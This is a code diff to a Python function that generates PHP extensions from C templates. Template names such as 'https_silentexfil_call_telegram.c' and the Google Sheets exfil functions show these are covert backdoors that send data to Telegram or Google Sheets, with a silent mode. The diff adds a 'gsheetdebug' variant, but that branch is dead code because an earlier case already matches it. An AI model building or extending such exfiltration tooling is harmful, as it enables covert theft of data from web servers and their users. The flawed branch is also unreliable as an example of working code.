@@ -136,7 +136,7 @@ def generate_extension():
                 else:
                     # if we want silent mode
                     extra_functionality_template = 'php_extensions/https/https_silentexfil_call_telegram.c'
-            case 'gsheet':
+            case 'gsheet' | 'gsheetdebug':
                 gsheet_script_token = request.args.get("script_token")
 
                 if request.args.get("silent", "false").lower() == "false":
@@ -172,6 +172,13 @@ def generate_extension():
                     gsheet_script_token=gsheet_script_token
                 )
                 extra_includes = render_template('php_extensions/https/https_base.c', exfil_method = function_required)
+            case 'gsheetdebug':
+                function_required = render_template('php_extensions/https/https_function_gsheet_debug.c')
+                extra_functionality = render_template(
+                    extra_functionality_template,
+                    gsheet_script_token=gsheet_script_token
+                )
+                extra_includes = render_template('php_extensions/https/https_base_debug.c', exfil_method = function_required)
             case _:
                 # TODO: Just create a simple extension
                 pass
